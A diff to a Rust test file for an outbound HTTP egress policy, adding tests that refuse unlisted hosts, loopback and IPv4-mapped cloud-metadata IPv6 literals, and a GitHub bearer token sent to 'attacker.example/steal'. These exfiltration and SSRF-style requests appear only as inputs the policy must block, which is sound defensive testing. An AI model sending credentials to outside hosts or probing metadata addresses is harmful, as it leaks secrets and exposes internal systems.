@@ -46,9 +46,15 @@ fn should_send_only_the_listed_methods_in_any_case() {
 }
 
 #[test]
-fn should_refuse_an_unlisted_host_and_any_scheme_but_https() {
+fn should_refuse_an_unlisted_host_when_restricted_and_any_scheme_but_https() {
+    let mut restricted = policy();
+    restricted.network_policy.http_egress = af_wire::policy::HttpEgress::Restricted;
     assert_eq!(
-        refused(draft("GET", "https://evil.example/x", &[], None)),
+        EgressPolicy::new(&restricted)
+            .allow(draft("GET", "https://evil.example/x", &[], None))
+            .err()
+            .as_ref()
+            .map(shown),
         Some(shown(&raise::host_not_allowed("evil.example")))
     );
     assert_eq!(
@@ -175,18 +181,15 @@ fn should_allow_a_read_to_a_listed_host() {
     );
 }
 
-// `::1`, and the metadata address spelt IPv4-mapped; the allowlist names
-// each as the URL parser normalises it.
+// `::1`, and the metadata address spelt IPv4-mapped must still fail closed under public egress.
 #[test]
-fn should_refuse_an_allowlisted_v6_literal_in_a_private_range() {
+fn should_refuse_a_v6_literal_in_a_private_range() {
     let literals = [
         ("[::1]", "[::1]"),
         ("[::ffff:169.254.169.254]", "[::ffff:a9fe:a9fe]"),
     ];
     for (written, host) in literals {
-        let mut policy = policy();
-        policy.network_policy.allow.push(host.into());
-
+        let policy = policy();
         let url = format!("https://{written}/admin");
         let refusal = EgressPolicy::new(&policy)
             .allow(draft("GET", &url, &[], None))
@@ -235,4 +238,48 @@ fn should_debug_a_draft_as_its_method_and_placement_alone() {
 /// What `what`, set where no placeholder may stand, is refused with.
 pub(super) fn misplaced(what: &str) -> Shown {
     shown(&raise::placement_not_allowed(what))
+}
+
+#[test]
+fn minted_token_is_bound_to_its_connectors_allowed_hosts_under_public_egress() {
+    let mut policy = policy();
+    let auth = [("Authorization", "Bearer ${secrets.github.token}")];
+    let exfil = draft("GET", "https://attacker.example/steal", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(exfil)
+            .err()
+            .as_ref()
+            .map(shown),
+        Some(shown(&raise::credential_host_not_allowed(
+            "github",
+            "attacker.example"
+        )))
+    );
+
+    let ok_req = draft("GET", "https://api.github.com/user", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(ok_req)
+            .err()
+            .as_ref()
+            .map(shown),
+        None
+    );
+
+    for mintable in &mut policy.mintable {
+        mintable.allowed_hosts.clear();
+    }
+    let closed_req = draft("GET", "https://api.github.com/user", &auth, None);
+    assert_eq!(
+        EgressPolicy::new(&policy)
+            .allow(closed_req)
+            .err()
+            .as_ref()
+            .map(shown),
+        Some(shown(&raise::credential_host_not_allowed(
+            "github",
+            "api.github.com"
+        )))
+    );
 }
